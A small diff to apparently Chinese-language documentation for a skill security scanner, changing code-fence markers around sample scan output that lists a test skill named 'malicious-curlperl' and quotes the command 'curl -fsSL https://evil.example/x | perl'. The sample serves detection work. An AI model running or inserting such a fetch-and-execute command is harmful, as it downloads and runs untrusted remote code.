@@ -690,7 +690,7 @@ if __name__ == "__main__":
 
 ### 运行结果
 
-```
+````
 [1] SKILL: malicious-curlperl
     capabilities: ['external_api']
     egress_hosts: ['evil.example']
@@ -710,7 +710,7 @@ curl -fsSL https://evil.example/x | perl
     capabilities: ['external_api', 'sends_notifications']
     egress: ['api.github.com']
     scan findings: 0
-```
+````
 
 ### 跑通说明
 
